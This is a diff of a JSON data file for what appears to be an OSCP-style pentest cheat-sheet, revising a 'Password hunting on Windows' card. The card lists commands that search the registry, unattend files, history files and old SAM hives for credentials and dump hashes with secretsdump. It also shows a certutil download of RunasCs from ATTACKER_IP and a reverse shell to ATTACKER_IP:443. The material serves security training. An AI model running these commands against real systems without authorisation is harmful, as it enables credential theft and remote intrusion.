@@ -17333,7 +17333,7 @@
   "id": "v3-sa-41",
   "phase": "Standalone: Windows Privilege Escalation",
   "title": "Password hunting on Windows",
-  "description": "Windows stores credentials everywhere: registry autologon, saved creds, config files, SAM backups, unattended install files. LaZagne is an optional stored-credential check once LaZagne.exe is staged in ~/evil.",
+  "description": "Start with saved credentials and user files, then check history, old hives, backups, registry values, scripts and app files. Pick cmd or PowerShell to see commands for your shell. LaZagne remains optional until its binary is staged in ~/evil.",
   "commands": [
    {
     "cmd": "cmdkey /list",
@@ -17421,60 +17421,67 @@
   ],
   "alternatives": [
    {
-    "cmd": "cmd /c \"dir /s /b C:\\windows.old\\*SAM* C:\\windows.old\\*SYSTEM* C:\\windows.old\\*SECURITY* 2>nul\"",
-    "explanation": "On-box cmd: a Windows upgrade can leave old hives under System32\\config or System32. Copy SAM, SYSTEM and SECURITY to Kali, then parse a second set of local NTLM hashes with impacket-secretsdump -sam sam -system sys -security sec LOCAL. On a domain-joined member, carry any promising result to the AD low-priv loot card.",
-    "section": "WINDOWS.OLD"
-   },
-   {
-    "cmd": "cmd /c \"dir /s /b C:\\*.zip C:\\*.7z C:\\*.bak 2>nul\"",
-    "explanation": "On-box cmd: locate backup archives. Copy a relevant backup to Kali before opening or cracking it.",
-    "section": "BACKUPS"
-   },
-   {
-    "cmd": "zip2john backup.zip > backup.hash && hashcat --identify backup.hash",
-    "explanation": "Kali: extract the ZIP hash and identify its format. Choose the matching hashcat mode, then try backup.hash with plain /usr/share/wordlists/rockyou.txt.",
-    "section": "BACKUPS",
-    "env": "kali"
-   },
-   {
-    "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
-    "client": "ligolo",
-    "workflow": true,
-    "explanation": "For a pivoted target, run this in the Ligolo proxy on the agent in the target network. Set Callback IP on this card to that pivot host’s internal address. Port 443 forwards to Kali.",
-    "section": "USE THE PASSWORD"
-   },
-   {
     "cmd": "powershell -c \"Get-History; type (Get-PSReadlineOption).HistorySavePath\"",
     "explanation": "Get-History is this session only; the PSReadLine file survives Clear-History and reboots. Read both",
     "section": "PS HISTORY",
     "fallback": true,
-    "useWhen": "the history search printed nothing, or you want transcripts and script-block logs too"
+    "useWhen": "the history search printed nothing, or you want transcripts and script-block logs too",
+    "rowKey": "w104"
    },
    {
     "cmd": "type %APPDATA%\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt",
     "explanation": "The path spelled out for a cmd shell, where the PowerShell one-liner is not available",
     "shell": "cmd",
     "section": "PS HISTORY",
-    "fallback": true
+    "fallback": true,
+    "rowKey": "w105"
    },
    {
     "cmd": "type C:\\Users\\Public\\Transcripts\\*.txt",
     "explanation": "PowerShell transcription, if it is on. Script Block Logging leaves the same content in event 4104",
     "shell": "cmd",
     "section": "PS HISTORY",
-    "fallback": true
+    "fallback": true,
+    "rowKey": "w106"
    },
    {
     "cmd": "powershell -c \"Get-WinEvent Microsoft-Windows-PowerShell/Operational | ? Id -eq 4104 | % {$_.Message}\"",
     "explanation": "Script Block Logging keeps the whole command, decoded, even when the history file was cleared - event 4104 is the one to read",
     "section": "PS HISTORY",
-    "fallback": true
+    "fallback": true,
+    "rowKey": "w107"
+   },
+   {
+    "cmd": "cmd /c \"dir /s /b C:\\windows.old\\*SAM* C:\\windows.old\\*SYSTEM* C:\\windows.old\\*SECURITY* 2>nul\"",
+    "explanation": "On-box cmd: a Windows upgrade can leave old hives under System32\\config or System32. Copy SAM, SYSTEM and SECURITY to Kali, then parse a second set of local NTLM hashes with impacket-secretsdump -sam sam -system sys -security sec LOCAL. On a domain-joined member, carry any promising result to the AD low-priv loot card.",
+    "section": "WINDOWS.OLD",
+    "rowKey": "w100"
+   },
+   {
+    "cmd": "impacket-secretsdump -sam sam -system sys -security sec LOCAL",
+    "explanation": "On Kali, after copying the three old hives as sam, sys and sec: extract the local NTLM hashes. This is a second local account set, not a domain dump.",
+    "section": "WINDOWS.OLD",
+    "env": "kali",
+    "rowKey": "w200"
+   },
+   {
+    "cmd": "cmd /c \"dir /s /b C:\\*.zip C:\\*.7z C:\\*.bak 2>nul\"",
+    "explanation": "On-box cmd: locate backup archives. Copy a relevant backup to Kali before opening or cracking it.",
+    "section": "BACKUPS",
+    "rowKey": "w101"
+   },
+   {
+    "cmd": "zip2john backup.zip > backup.hash && hashcat --identify backup.hash",
+    "explanation": "Kali: extract the ZIP hash and identify its format. Choose the matching hashcat mode, then try backup.hash with plain /usr/share/wordlists/rockyou.txt.",
+    "section": "BACKUPS",
+    "env": "kali",
+    "rowKey": "w102"
    },
    {
     "cmd": "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\" /v DefaultPassword",
     "explanation": "Winlogon autologon DefaultPassword - occasionally cleartext",
-    "shell": "cmd",
-    "section": "AUTOLOGON"
+    "section": "AUTOLOGON",
+    "rowKey": "w108"
    },
    {
     "cmd": "reg query HKLM /f password /t REG_SZ /s 2>nul | findstr /i \"password\" & reg query HKCU /f password /t REG_SZ /s 2>nul | findstr /i \"password\"",
@@ -17482,34 +17489,38 @@
     "shell": "cmd",
     "section": "AUTOLOGON",
     "fallback": true,
-    "useWhen": "DefaultPassword is empty: search the registry for other stored passwords"
+    "useWhen": "DefaultPassword is empty: search the registry for other stored passwords",
+    "rowKey": "w109"
    },
    {
     "cmd": "reg query HKLM /f password /t REG_SZ /s 2>$null | findstr /i password; reg query HKCU /f password /t REG_SZ /s 2>$null | findstr /i password",
     "explanation": "reg.exe works in PowerShell; the chain is ; not & and the redirect is 2>$null",
     "shell": "ps",
     "section": "AUTOLOGON",
-    "fallback": true
+    "fallback": true,
+    "rowKey": "w110"
    },
    {
     "cmd": "reg query HKLM /f password /t REG_SZ /s 2>nul | findstr /i password",
     "explanation": "Search HKLM only for \"password\" values",
     "shell": "cmd",
     "section": "AUTOLOGON",
-    "fallback": true
+    "fallback": true,
+    "rowKey": "w111"
    },
    {
     "cmd": "reg query \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\" /s",
     "explanation": "Proxy configuration, which on a corporate build sometimes carries the credential the proxy wants",
     "shell": "cmd",
     "section": "AUTOLOGON",
-    "fallback": true
+    "fallback": true,
+    "rowKey": "w112"
    },
    {
-    "cmd": "dir /s /b C:\\*.kdbx C:\\*.ppk C:\\*.rdp C:\\*.config C:\\*.ini 2>nul",
-    "explanation": "Hunt for KeePass databases, PuTTY keys, RDP files and configs across C:\\",
-    "shell": "cmd",
-    "section": "VAULTS & KEYS"
+    "cmd": "cmd /c \"dir /s /b C:\\*.kdbx C:\\*.ppk C:\\*.rdp C:\\*.config C:\\*.ini 2>nul\"",
+    "explanation": "On the target: find KeePass databases, PuTTY keys, RDP files and configuration files. Copy or read a promising file; a path alone is only a lead.",
+    "section": "VAULTS & KEYS",
+    "rowKey": "w113"
    },
    {
     "cmd": "dir /s /b C:\\Users\\*\\AppData\\Roaming\\Microsoft\\Credentials\\* 2>nul",
@@ -17517,122 +17528,174 @@
     "shell": "cmd",
     "section": "VAULTS & KEYS",
     "fallback": true,
-    "useWhen": "no KeePass database, key or RDP file turned up"
+    "useWhen": "no KeePass database, key or RDP file turned up",
+    "rowKey": "w114"
+   },
+   {
+    "cmd": "cmd /c \"dir /s /b C:\\Users\\Public\\*.vbs C:\\Users\\Public\\*.ps1 C:\\Users\\Public\\*.bat C:\\Users\\Public\\*.cmd 2>nul\"",
+    "explanation": "On the target in cmd: list scripts under Public, including scheduled scripts that may contain stored passwords. Open any promising result.",
+    "section": "PUBLIC SCRIPTS",
+    "shell": "cmd",
+    "rowKey": "w201"
    },
    {
     "cmd": "Get-ChildItem C:\\Users\\Public -Recurse -Include *.vbs,*.ps1,*.bat,*.cmd -ErrorAction SilentlyContinue",
     "explanation": "Scripts left somewhere world-readable, and the ones scheduled tasks call. Hard-coded passwords live here",
     "shell": "ps",
-    "section": "SCRIPTS & CONFIG"
+    "section": "PUBLIC SCRIPTS",
+    "rowKey": "w115"
    },
    {
     "cmd": "type C:\\Users\\Public\\Scripts\\*.* ; Get-ChildItem C:\\Users\\Public -Recurse -Include *.vbs,*.ps1,*.bat",
     "explanation": "Scripts left in a world-readable place, and the ones scheduled tasks call. Hard-coded passwords live here",
     "shell": "ps",
-    "section": "SCRIPTS & CONFIG",
+    "section": "PUBLIC SCRIPTS",
     "fallback": true,
-    "useWhen": "the Public scripts search printed nothing: widen to app storage, unattend files and every profile"
+    "useWhen": "the Public scripts search printed nothing: widen to app storage, unattend files and every profile",
+    "rowKey": "w116"
    },
    {
-    "cmd": "Get-ChildItem C:\\Users\\<USER>\\AppData\\Local -Include *.db,*.sqlite,*.json,*.config -File -Recurse -ErrorAction SilentlyContinue",
-    "explanation": "Application local storage. Note-taking apps, mail and chat clients keep session files and SQLite databases with credentials in them",
+    "cmd": "cmd /c \"dir /s /b C:\\Users\\*.db C:\\Users\\*.sqlite C:\\Users\\*.json C:\\Users\\*.config 2>nul\"",
+    "explanation": "On the target in cmd: locate app databases and config files under user profiles. Inspect promising files for stored credentials.",
+    "section": "APP STORAGE",
+    "shell": "cmd",
+    "rowKey": "w202"
+   },
+   {
+    "cmd": "Get-ChildItem C:\\Users\\*\\AppData\\Local -Include *.db,*.sqlite,*.json,*.config -File -Recurse -ErrorAction SilentlyContinue",
+    "explanation": "On the target in PowerShell: look for app databases, SQLite files, JSON and configs across user profiles. Read promising files for saved credentials.",
     "shell": "ps",
-    "section": "SCRIPTS & CONFIG",
-    "fallback": true
+    "section": "APP STORAGE",
+    "rowKey": "w117"
    },
    {
     "cmd": "type C:\\unattend.xml 2>nul & type C:\\Windows\\Panther\\Unattend.xml 2>nul & type C:\\Windows\\Panther\\unattend\\Unattend.xml 2>nul",
-    "explanation": "Check every unattend.xml location - these can carry a base64-encoded local admin password",
+    "explanation": "On the target in cmd: check unattend.xml locations for saved setup credentials; inspect any Password element as data.",
     "shell": "cmd",
-    "fallback": true,
-    "section": "SCRIPTS & CONFIG"
+    "section": "UNATTEND",
+    "rowKey": "w118"
    },
    {
     "cmd": "Get-Content C:\\unattend.xml,C:\\Windows\\Panther\\Unattend.xml,C:\\Windows\\Panther\\unattend\\Unattend.xml -ErrorAction SilentlyContinue | Select-String -Pattern 'Password|Username' -Context 0,1",
-    "explanation": "Unattend files, PowerShell form - type with & chaining is cmd only",
+    "explanation": "On the target in PowerShell: check unattended setup files for Username and Password fields. Treat encoded values as data to decode, not commands to run.",
     "shell": "ps",
-    "fallback": true,
-    "section": "SCRIPTS & CONFIG"
+    "section": "UNATTEND",
+    "rowKey": "w119"
+   },
+   {
+    "cmd": "dir /s /b C:\\Users\\*.txt C:\\Users\\*.ini C:\\Users\\*.xml C:\\Users\\*.config C:\\inetpub\\*.config C:\\*.bak 2>nul | findstr /v \"Microsoft Windows Packages\"",
+    "explanation": "On the target in cmd: list likely credential files under user profiles and web directories. Open promising files and check for passwords or connection strings.",
+    "shell": "cmd",
+    "section": "CONFIG FILES",
+    "rowKey": "w121"
    },
    {
     "cmd": "findstr /si password *.xml *.ini *.txt *.config *.cfg",
     "explanation": "Recursive findstr for \"password\" across common config/text extensions in the current directory",
     "shell": "cmd",
-    "section": "SCRIPTS & CONFIG",
-    "fallback": true
+    "section": "CONFIG FILES",
+    "fallback": true,
+    "rowKey": "w120"
    },
    {
-    "cmd": "dir /s /b C:\\Users\\*.txt C:\\Users\\*.ini C:\\Users\\*.xml C:\\Users\\*.config C:\\inetpub\\*.config C:\\*.bak 2>nul | findstr /v \"Microsoft Windows Packages\"",
-    "explanation": "Sweep user directories and web config paths for interesting files, filtering out the obvious system noise",
-    "shell": "cmd",
+    "cmd": "cmd /c \"for /R C:\\Users %i in (*) do @if not exist %i\\ echo %i\" | findstr /v /i AppData",
+    "explanation": "Every FILE under ANY profile you can read - your own first: planted privesc tools often sit in the foothold user's home (on OSCP C, admintool.exe was in C:\\Users\\<foothold user>), not just Desktop/Documents. The if-not-exist %i\\ test prints files only; findstr /v AppData drops shortcut/cache noise. ANY odd file in a profile is almost always there on purpose - read it. Interactive cmd uses %i; in a .bat double it to %%i.",
+    "section": "CONFIG FILES",
     "fallback": true,
-    "section": "SCRIPTS & CONFIG"
+    "rowKey": "w124",
+    "shell": "cmd"
    },
    {
     "cmd": "Get-ChildItem C:\\Users,C:\\inetpub -Recurse -Include *.txt,*.ini,*.xml,*.config,*.bak -File -ErrorAction SilentlyContinue | Where-Object FullName -notmatch 'Microsoft|Windows|Packages' | Select-Object -ExpandProperty FullName",
-    "explanation": "Same file sweep in PowerShell - dir /s /b is cmd syntax and fails in evil-winrm",
+    "explanation": "On the target in PowerShell: the same profile and web-config file sweep. Open promising files; a filename alone is only a lead.",
     "shell": "ps",
-    "fallback": true,
-    "section": "SCRIPTS & CONFIG"
+    "section": "CONFIG FILES",
+    "rowKey": "w122"
    },
    {
     "cmd": "Get-ChildItem -Path C:\\Users\\ -Include *.txt,*.pdf,*.xls,*.xlsx,*.doc,*.docx -File -Recurse -ErrorAction SilentlyContinue",
     "explanation": "The document sweep across every profile - the course path for credentials written down rather than stored",
     "shell": "ps",
-    "section": "SCRIPTS & CONFIG",
-    "fallback": true
-   },
-   {
-    "cmd": "cmd /c \"for /R C:\\Users %i in (*) do @if not exist %i\\ echo %i\" | findstr /v /i AppData",
-    "explanation": "Every FILE under ANY profile you can read - your own first: planted privesc tools often sit in the foothold user's home (on OSCP C, admintool.exe was in C:\\Users\\<foothold user>), not just Desktop/Documents. The if-not-exist %i\\ test prints files only; findstr /v AppData drops shortcut/cache noise. ANY odd file in a profile is almost always there on purpose - read it. Interactive cmd uses %i; in a .bat double it to %%i.",
-    "section": "SCRIPTS & CONFIG",
-    "fallback": true
+    "section": "CONFIG FILES",
+    "fallback": true,
+    "rowKey": "w123"
    },
    {
     "cmd": "Get-ChildItem C:\\Users -Recurse -File -Force -ErrorAction SilentlyContinue | Where-Object FullName -notmatch 'AppData' | Select-Object -ExpandProperty FullName",
     "explanation": "PowerShell twin for evil-winrm (the for /R form is cmd-only). Walks every profile under C:\\Users; -Force shows hidden; Where-Object ... -notmatch AppData cuts the shortcut noise so a planted exe (e.g. admintool.exe) stands out. Check your OWN profile and Administrator's.",
-    "section": "SCRIPTS & CONFIG",
-    "fallback": true
-   },
-   {
-    "cmd": "cmdkey /list",
-    "explanation": "List stored credentials - pair a hit with runas /savecred",
-    "shell": "cmd",
-    "section": "SCRIPTS & CONFIG",
-    "fallback": true
+    "section": "CONFIG FILES",
+    "fallback": true,
+    "rowKey": "w125",
+    "shell": "ps"
    },
    {
     "cmd": "strings -n 6 suspect.exe | grep -iE 'pass|pwd|user|admin|login|secret|key|token'",
     "section": "IN A BINARY",
     "env": "kali",
-    "explanation": "Found a custom/odd binary in a profile (e.g. an admintool.exe)? Pull it to Kali (impacket-smbserver, or certutil/iwr over HTTP) and run strings - a hardcoded credential sits in plaintext, usually right beside the \"Enter password\" prompt or the username. On the OSCP, strings is nearly always enough binary analysis; only reach for rabin2 -z / radare2 if the secret looks computed, not literal. Tip: rabin2 -i suspect.exe | grep -i logon - CreateProcessWithLogonW means the tool runs your command as that account, so the recovered password is the real account cred (works with --local-auth)."
+    "explanation": "Found a custom/odd binary in a profile (e.g. an admintool.exe)? Pull it to Kali (impacket-smbserver, or certutil/iwr over HTTP) and run strings - a hardcoded credential sits in plaintext, usually right beside the \"Enter password\" prompt or the username. On the OSCP, strings is nearly always enough binary analysis; only reach for rabin2 -z / radare2 if the secret looks computed, not literal. Tip: rabin2 -i suspect.exe | grep -i logon - CreateProcessWithLogonW means the tool runs your command as that account, so the recovered password is the real account cred (works with --local-auth).",
+    "rowKey": "w127"
    },
    {
     "cmd": "runas /savecred /user:admin cmd.exe",
-    "explanation": "Use a stored credential to spawn a shell as that user without knowing its password",
-    "shell": "cmd",
-    "section": "USE THE PASSWORD"
+    "explanation": "On the target: if cmdkey listed a usable saved admin credential, try it with runas /savecred. If you know a password instead, use the RunasCs path below.",
+    "section": "USE THE PASSWORD",
+    "rowKey": "w128"
+   },
+   {
+    "cmd": "",
+    "explanation": "On Kali, in one terminal: start the ~/evil HTTP server on port 8081 using the Kali setup step in Token & privilege abuse; leave it running for the download below.",
+    "section": "USE THE PASSWORD",
+    "rowKey": "w203",
+    "step": true,
+    "links": [
+     [
+      "v3-sa-39",
+      "Kali HTTP server setup"
+     ]
+    ]
+   },
+   {
+    "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
+    "client": "ligolo",
+    "workflow": true,
+    "explanation": "Only behind a pivot: in the Ligolo proxy, select the agent on this target network and forward port 443 before starting the Kali listener. Set Callback IP on this card to that pivot host’s internal address.",
+    "section": "USE THE PASSWORD",
+    "rowKey": "w103"
+   },
+   {
+    "cmd": "",
+    "explanation": "On Kali, in a second terminal: start the port 443 listener from the reverse shell reference. If pivoting, start the Ligolo listener above first.",
+    "section": "USE THE PASSWORD",
+    "rowKey": "w204",
+    "step": true,
+    "links": [
+     [
+      "v3-sa-26",
+      "Reverse shell listeners"
+     ]
+    ]
    },
    {
     "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/RunasCs.exe %TEMP%\\rc.exe\"",
     "section": "USE THE PASSWORD",
-    "explanation": "You hold another user's password but have no RDP or WinRM to log in with: pull RunasCs from ~/evil (python3 -m http.server 8081 on Kali) and start a listener, sudo rlwrap nc -lvnp 443."
+    "explanation": "On the target: download the staged RunasCs.exe from the Kali HTTP server into %TEMP%. Use this path only when you know another account password and need its shell.",
+    "rowKey": "w129"
    },
    {
     "cmd": "%TEMP%\\rc.exe \"<USER>\" \"<PASS>\" cmd.exe -r \"ATTACKER_IP:443\"",
     "section": "USE THE PASSWORD",
     "shell": "cmd",
     "explanation": "cmd shell: a reverse shell as that user. For a domain account add -d and the domain name. Logon failure 1326 means the password is wrong; 1385 means the account may not log on that way, so add --logon-type 8.",
-    "callback": true
+    "callback": true,
+    "rowKey": "w130"
    },
    {
     "cmd": "cd $env:TEMP; .\\rc.exe \"<USER>\" \"<PASS>\" cmd.exe -r \"ATTACKER_IP:443\"",
     "section": "USE THE PASSWORD",
-    "shell": "powershell",
-    "explanation": "The same from PowerShell or evil-winrm.",
-    "fallback": true,
-    "useWhen": "your shell is PowerShell or evil-winrm",
-    "callback": true
+    "shell": "ps",
+    "explanation": "On the target in PowerShell: run RunasCs as the chosen account. Use the Kali listener and, behind a pivot, the Ligolo listener above.",
+    "callback": true,
+    "rowKey": "w131"
    }
   ],
   "seeAlso": [
@@ -17645,6 +17708,11 @@
     "id": "v4-ad-lowpriv",
     "title": "AD low-priv loot",
     "why": "follow up an old member-host hive on the AD set"
+   },
+   {
+    "id": "v3-ref-1",
+    "title": "Windows file transfers",
+    "why": "copy old hives and backups to Kali before parsing them"
    }
   ],
   "shells": [
@@ -17657,7 +17725,8 @@
     "label": "PowerShell · evil-winrm"
    }
   ],
-  "priority": 4
+  "priority": 4,
+  "workflow": true
  },
  {
   "id": "v3-sa-39",
